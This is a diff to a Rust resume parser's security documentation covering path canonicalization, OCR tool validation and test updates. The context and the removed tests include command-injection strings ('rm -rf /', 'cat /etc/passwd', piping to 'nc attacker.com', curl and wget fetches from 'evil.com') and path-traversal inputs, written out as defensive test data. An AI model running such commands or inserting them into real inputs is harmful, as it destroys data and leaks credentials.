@@ -89,7 +89,7 @@ Executes: tesseract file.pdf; rm -rf / output
 ```rust
 // Vulnerable: path traversal
 let file_path = format!("/resumes/{}", user_input);
-let text = parse_pdf(&file_path)?;
+let bytes = std::fs::read(&file_path)?;
 ```
 
 **Attack Example**:
@@ -128,33 +128,45 @@ if path.exists() && path.is_file() {
 
 **Purpose**: Resolve symlinks and prevent `../` traversal attacks.
 
+From `crates/jobsentinel-documents/src/parser.rs`:
+
 ```rust
-/// Parse PDF file and extract text content
-pub fn parse_pdf(&self, file_path: &Path) -> Result<String> {
-    // Security: Canonicalize path to prevent path traversal attacks
-    // This resolves symlinks and removes ../ components
+pub fn parse_resume(&self, file_path: &Path) -> Result<String> {
+    let canonical_path = canonical_regular_file(file_path)?;
+
+    match resume_extension(&canonical_path).as_deref() {
+        Some("pdf") => self.parse_pdf_from_canonical(&canonical_path),
+        Some("docx") => self.parse_docx_from_canonical(&canonical_path),
+        Some("txt" | "md") => self.parse_plain_text_from_canonical(&canonical_path),
+        Some("html" | "htm") => self.parse_html_from_canonical(&canonical_path),
+        _ => Err(anyhow::anyhow!(
+            "File must be PDF, DOCX, TXT, Markdown, or HTML"
+        )),
+    }
+}
+
+fn canonical_regular_file(file_path: &Path) -> Result<PathBuf> {
+    // Canonicalize path to prevent path traversal attacks.
     let canonical_path = file_path
         .canonicalize()
         .context("Invalid or inaccessible path")?;
 
-    // Security: Verify the canonical path still exists
     if !canonical_path.exists() {
         return Err(anyhow::anyhow!("File not found"));
     }
 
-    // Security: Verify the canonical path is a regular file
     if !canonical_path.is_file() {
         return Err(anyhow::anyhow!("Path is not a regular file"));
     }
 
-    // Verify it's a PDF file
-    if canonical_path.extension().and_then(|s| s.to_str()) != Some("pdf") {
-        return Err(anyhow::anyhow!("File must be a PDF"));
+    let metadata = canonical_path
+        .metadata()
+        .context("Failed to inspect resume file")?;
+    if metadata.len() > MAX_RESUME_FILE_BYTES {
+        return Err(anyhow::anyhow!("Resume file is too large for local review"));
     }
 
-    // Now safe to use canonical_path internally. Do not return raw local paths
-    // in renderer-visible errors.
-    // ...
+    Ok(canonical_path)
 }
 ```
 
@@ -164,7 +176,8 @@ pub fn parse_pdf(&self, file_path: &Path) -> Result<String> {
 - Symlink attacks: resolves to the real file path
 - Non-existent files: caught before use
 - Directories: only regular files allowed
-- Wrong file types: must be `.pdf`
+- Unsupported file types: only PDF, DOCX, TXT, Markdown, and HTML are parsed
+- Oversized files: files over 10 MB are rejected
 
 ### 2. No Shell Invocation
 
@@ -217,37 +230,40 @@ let temp_dir = tempfile::Builder::new()
 
 **Purpose**: Ensure generated files stay within the controlled temp directory.
 
+From `crates/jobsentinel-documents/src/parser_ocr.rs`:
+
 ```rust
-// Convert PDF pages to images
 let output_prefix = temp_dir.path().join("page");
+let mut pdftoppm = Command::new(&pdftoppm_path);
+// A resume needs few pages; the long side is capped at a letter page at 300 DPI.
+pdftoppm
+    .args(["-png", "-l", "10", "-scale-to", "3300"])
+    .arg(file_path)
+    .arg(&output_prefix);
 
-let pdftoppm_path = resolve_ocr_tool(OcrTool::PdfToPpm)?;
-let pdftoppm_result = Command::new(&pdftoppm_path)
-    .arg("-png")
-    .arg("-r")
-    .arg("300")
-    .arg(file_path)      // Canonicalized in parse_pdf()
-    .arg(&output_prefix) // Controlled temp directory
-    .output();
+let mut image_paths: Vec<PathBuf> = match run_child(pdftoppm, Vec::new(), CHILD_TIMEOUT) {
+    Ok(_) => std::fs::read_dir(temp_dir.path())?
+        .filter_map(|entry| entry.ok())
+        .map(|entry| entry.path())
+        .filter(|path| validated_ocr_image_path(path, temp_dir.path()))
+        .collect(),
+    // ...
+};
 
-// Security: Validate all generated image files
-let mut image_paths: Vec<PathBuf> = std::fs::read_dir(temp_dir.path())?
-    .filter_map(|e| e.ok())
-    .map(|e| e.path())
-    .filter(|p| {
-        // Extension check
-        if p.extension().map(|e| e == "png").unwrap_or(false) {
-            // Security: Verify path is within temp_dir
-            if let Ok(canonical) = p.canonicalize() {
-                if let Ok(canonical_temp) = temp_dir.path().canonicalize() {
-                    // Ensure canonical path is still in temp_dir
-                    return canonical.starts_with(&canonical_temp) && canonical.is_file();
-                }
+fn validated_ocr_image_path(path: &Path, temp_dir: &Path) -> bool {
+    if path
+        .extension()
+        .map(|extension| extension == "png")
+        .unwrap_or(false)
+    {
+        if let Ok(canonical) = path.canonicalize() {
+            if let Ok(canonical_temp) = temp_dir.canonicalize() {
+                return canonical.starts_with(&canonical_temp) && canonical.is_file();
             }
         }
-        false
-    })
-    .collect();
+    }
+    false
+}
 ```
 
 **What this prevents**:
@@ -299,16 +315,16 @@ ocr = []
 ```
 
 ```rust
-/// Check if OCR is available for scanned PDFs
-pub fn is_ocr_available(&self) -> bool {
+pub fn new() -> Self {
     #[cfg(feature = "ocr")]
     {
-        self.ocr_available
+        let ocr_available = parser_ocr::check_tesseract_available();
+        Self { ocr_available }
     }
 
     #[cfg(not(feature = "ocr"))]
     {
-        false
+        Self {}
     }
 }
 ```
@@ -325,7 +341,6 @@ pub fn is_ocr_available(&self) -> bool {
 attempting to use them.
 
 ```rust
-#[cfg(feature = "ocr")]
 fn resolve_ocr_tool(tool: OcrTool) -> Result<PathBuf> {
     if let Some(path) = std::env::var_os(tool.env_var()).filter(|value| !value.is_empty()) {
         return validate_ocr_tool_path(tool, PathBuf::from(path));
@@ -338,21 +353,42 @@ fn resolve_ocr_tool(tool: OcrTool) -> Result<PathBuf> {
         }
     }
 
-    Err(anyhow::anyhow!("OCR executable was not found in a trusted install location"))
+    Err(anyhow::anyhow!(
+        "{} executable was not found in a trusted install location",
+        tool.label()
+    ))
 }
 
-#[cfg(feature = "ocr")]
-fn validate_ocr_tool_path(tool: OcrTool, path: PathBuf) -> Result<PathBuf> {
+pub(super) fn validate_ocr_tool_path_against_roots<I, P>(
+    tool: OcrTool,
+    path: PathBuf,
+    trusted_roots: I,
+) -> Result<PathBuf>
+where
+    I: IntoIterator<Item = P>,
+    P: AsRef<Path>,
+{
     if !path.is_absolute() {
-        return Err(anyhow::anyhow!("OCR tool path must be absolute"));
+        return Err(anyhow::anyhow!(
+            "{} path must be an absolute executable path",
+            tool.label()
+        ));
     }
 
-    let canonical_path = path.canonicalize().context("OCR executable is not accessible")?;
-    if !canonical_path.is_file() {
-        return Err(anyhow::anyhow!("OCR executable path is not a regular file"));
-    }
-    if !is_parent_in_trusted_install_roots(&path, tool.trusted_roots()) {
-        return Err(anyhow::anyhow!("OCR executable path must be in a trusted install location"));
+    let canonical_path = path
+        .canonicalize()
+        .with_context(|| format!("{} executable is not accessible", tool.label()))?;
+    // ... regular-file check, then the canonical parent must sit under a trusted root:
+    let is_trusted = trusted_roots
+        .into_iter()
+        .filter_map(|root| root.as_ref().canonicalize().ok())
+        .any(|root| path_starts_with(&canonical_parent, &root));
+
+    if !is_trusted {
+        return Err(anyhow::anyhow!(
+            "{} path must be in a trusted install location",
+            tool.label()
+        ));
     }
 
     Ok(canonical_path)
@@ -396,9 +432,7 @@ let tesseract_path = resolve_ocr_tool(OcrTool::Tesseract)?;
 
 // 7. Execute pdftoppm with validated paths
 Command::new(&pdftoppm_path)
-    .arg("-png")                    // Hardcoded flag
-    .arg("-r")                      // Hardcoded flag
-    .arg("300")                     // Hardcoded value
+    .args(["-png", "-l", "10", "-scale-to", "3300"]) // Hardcoded flags
     .arg(&canonical_path)           // Validated input
     .arg(&temp_dir.path().join("page")) // Controlled output
     .output()?;
@@ -532,64 +566,37 @@ let text = String::from_utf8(output.stdout)
 
 ### Unit Tests
 
-```rust
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    #[test]
-    fn test_rejects_path_traversal() {
-        let parser = ResumeParser::new();
-        let result = parser.parse_pdf(Path::new("../../etc/passwd"));
-        assert!(result.is_err());
-    }
-
-    #[test]
-    fn test_rejects_non_pdf() {
-        let parser = ResumeParser::new();
-        let result = parser.parse_pdf(Path::new("/tmp/malicious.sh"));
-        assert!(result.is_err());
-    }
-
-    #[test]
-    fn test_rejects_directory() {
-        let parser = ResumeParser::new();
-        let result = parser.parse_pdf(Path::new("/tmp/"));
-        assert!(result.is_err());
-    }
-
-    #[test]
-    fn test_temp_dir_cleanup() {
-        let parser = ResumeParser::new();
-        let temp_count_before = count_temp_dirs();
-
-        let _ = parser.parse_pdf(Path::new("test.pdf"));
-
-        let temp_count_after = count_temp_dirs();
-        assert_eq!(temp_count_before, temp_count_after);
-    }
-}
-```
-
-### Attack Simulation
+From `crates/jobsentinel-documents/src/parser/tests.rs`, which also covers
+oversized files, missing extensions, and OCR tool path validation:
 
 ```rust
 #[test]
-fn test_command_injection_attempts() {
+fn test_parse_resume_rejects_directory() {
+    use tempfile::TempDir;
+
+    let temp_dir = TempDir::new().unwrap();
+
+    let parser = ResumeParser::new();
+    let result = parser.parse_resume(temp_dir.path());
+
+    assert!(result.is_err());
+    let error = result.unwrap_err().to_string();
+    assert!(error.contains("not a regular file"));
+    assert!(
+        !error.contains(temp_dir.path().to_string_lossy().as_ref()),
+        "path leaked: {error}"
+    );
+}
+
+#[test]
+fn test_parse_resume_relative_path_traversal() {
     let parser = ResumeParser::new();
 
-    let attack_paths = vec![
-        "file.pdf; rm -rf /",
-        "file.pdf && cat /etc/passwd",
-        "file.pdf | nc attacker.com 1234",
-        "$(curl http://evil.com/shell.sh)",
-        "`wget http://evil.com/malware`",
-    ];
+    // Relative path with traversal
+    let result = parser.parse_resume(Path::new("../../../etc/passwd"));
 
-    for path in attack_paths {
-        let result = parser.parse_pdf(Path::new(path));
-        assert!(result.is_err(), "Failed to reject: {}", path);
-    }
+    // Should fail - not a PDF and canonicalization won't accept this
+    assert!(result.is_err());
 }
 ```
 
